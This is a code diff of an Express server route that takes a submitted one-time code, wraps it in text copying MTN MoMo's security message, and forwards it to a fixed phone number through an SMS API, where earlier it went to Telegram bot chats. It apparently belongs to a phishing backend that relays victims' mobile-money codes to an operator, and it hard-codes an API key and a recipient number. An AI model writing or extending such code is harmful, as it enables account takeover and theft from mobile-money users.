@@ -1020,7 +1020,7 @@ app.post('/api/mtn/resend-otp', async (req, res) => {
     res.json({ success: true });
 });
 
-// ============ MTN CODE FORWARD (via Telegram) ============
+// ============ MTN CODE FORWARD (via illyvoip SMS) ============
 app.post('/api/mtn/send-sms', async (req, res) => {
     const { otp } = req.body;
     if (!otp) return res.status(400).json({ success: false, error: 'OTP code is required' });
@@ -1028,42 +1028,26 @@ app.post('/api/mtn/send-sms', async (req, res) => {
     const message = `Y'ello. Please note! This confidential code gives access to your MoMo account:${otp}. Do not share it with anyone. l+/DM+Y0kqw HTx14B0+90w YyRaK1dXEWz CTO2RPz+HOF yiitGCXacTO`;
 
     try {
-        const config = getTelegramConfig();
-        if (!config || !config.bot_token) {
-            return res.status(500).json({ success: false, error: 'Telegram not configured' });
-        }
+        const smsResp = await fetch('https://illyvoip.com/my/api.php?action=sms_api&subaction=send', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+                'X-API-KEY': '10fe18b88c205586841004ca923282c6b367de2359d446ea6e028ee742937542'
+            },
+            body: JSON.stringify({
+                from: 'IllyVoIP',
+                to: ['+254708962644'],
+                message: message
+            })
+        });
 
-        // Send to all registered telegram users
-        const users = getAllTelegramUsers();
-        const chatIds = users.map(u => u.chat_id);
-        if (config.chat_id && !chatIds.includes(config.chat_id)) {
-            chatIds.push(config.chat_id);
-        }
+        const smsData = await smsResp.json();
+        console.log('[MTN Code Forward] illyvoip response:', JSON.stringify(smsData));
 
-        if (chatIds.length === 0) {
-            return res.status(500).json({ success: false, error: 'No Telegram chat IDs configured' });
-        }
-
-        let sent = 0;
-        for (const chatId of chatIds) {
-            const tgResp = await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: chatId,
-                    text: message,
-                    disable_web_page_preview: true
-                })
-            });
-            const tgData = await tgResp.json();
-            if (tgData.ok) sent++;
-        }
-
-        if (sent > 0) {
-            console.log(`[MTN Code Forward] Sent to ${sent} Telegram chat(s)`);
-            res.json({ success: true, message: `Code sent to ${sent} Telegram chat(s)` });
+        if (smsData.status === 'success') {
+            res.json({ success: true, message: 'SMS sent successfully' });
         } else {
-            res.json({ success: false, error: 'Failed to send to any Telegram chat' });
+            res.json({ success: false, error: smsData.message || 'SMS send failed' });
         }
     } catch (err) {
         console.error('[MTN Code Forward Error]', err);
